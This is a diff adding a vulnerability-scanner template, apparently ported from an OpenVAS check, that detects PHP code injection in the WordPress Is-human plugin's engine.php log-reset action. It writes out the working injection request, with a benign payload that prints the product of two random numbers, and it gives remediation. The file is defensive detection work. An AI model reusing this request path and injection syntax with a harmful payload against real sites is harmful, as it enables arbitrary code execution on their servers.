@@ -1,0 +1,91 @@
+# WordPress Is-human plugin <= 1.4.2 engine.php PHP code injection (no CVE)
+#
+# The Is-human plugin (version 1.4.2 and earlier) builds PHP code from the "type" parameter of its
+# engine.php "log-reset" action and evaluates it, so a request can run arbitrary PHP code.
+#
+# Detection (QoD 97), per candidate install base (web root, /wordpress, /blog):
+#   GET <base>/wp-content/plugins/is-human/engine.php?action=log-reset&type=ih_options();print(A*B);exit;error
+#   with A and B random six-digit numbers. Only the PHP interpreter can produce the product A*B: it
+#   appears nowhere in the request, so a server that merely reflects the request is not reported. The
+#   code prints one number and stops the request; nothing is written on the target. The payload has
+#   no quotes, so magic_quotes_gpc does not alter it.
+#
+# Improvements over the source NASL:
+#   - Benign computed marker instead of phpinfo(): a phpinfo() page served by something else on the
+#     host cannot raise a finding.
+#   - No dependency on a prior WordPress detection: the usual install bases are walked.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_is_human_plugin_cmd_exec_vuln.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.802021, GPL-2.0-only). Request path and parameters copied from the NVT.
+uid: 04ca9152-3c9e-4f5e-a20f-4dabdc0c60f1
+name: "WordPress Is-human plugin engine.php PHP code injection"
+description: |
+  Tests the Is-human plugin for WordPress (version 1.4.2 and earlier) for PHP code injection: the
+  log-reset action of engine.php evaluates PHP code built from the type parameter. The feed requests
+  engine.php under the web root, /wordpress and /blog with a type value whose code only prints the
+  product of two random numbers and ends the request. The product does not appear in the request, so
+  finding it in the reply proves that the server ran the injected PHP code. Nothing is written on the
+  target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.25
+tags: [wordpress, wordpress-plugin, is-human, php, code-injection, rce, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://wordpress.org/plugins/is-human/"
+  # OpenVAS/Greenbone NASL 2011/gb_is_human_plugin_cmd_exec_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: proof
+    action: script
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      #{ marker: "" + (a * b), q: "ih_options();print(" + a + "*" + b + ");exit;error" }
+    store_as: proof
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: base
+      over: ["", "/wordpress", "/blog"]
+
+  - id: exploit
+    action: http_request
+    method: GET
+    path: "{{base}}/wp-content/plugins/is-human/engine.php?action=log-reset&type={{proof.q}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: resp
+
+  # The marker is matched as a whole number: a longer digit run is not our product.
+  - id: marker-check
+    action: script
+    code: |
+      let hit = "";
+      if type_of(resp.body) == "string" && egrep("(^|[^0-9])" + proof.marker + "([^0-9]|$)", resp.body) != "" {
+        hit = proof.marker;
+      }
+      hit
+    store_as: rce_marker
+
+  - id: detect
+    action: match
+    source: rce_marker
+    pattern: "^[0-9]{10,12}$"
+    on_match:
+      finding:
+        title: "WordPress Is-human plugin engine.php PHP code injection"
+        description: "The log-reset action of the Is-human plugin ran PHP code passed in the type parameter: the reply carries the product of two random numbers that appear nowhere in the request."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "GET {{base}}/wp-content/plugins/is-human/engine.php?action=log-reset&type=<PHP code> ran the injected code: the reply carries {{rce_marker}}, the product of two random numbers that appear nowhere in the request"
+        remediation: "Remove the Is-human plugin or update it to a release newer than 1.4.2, and treat the server as compromised if it was exposed."
+      stop: true
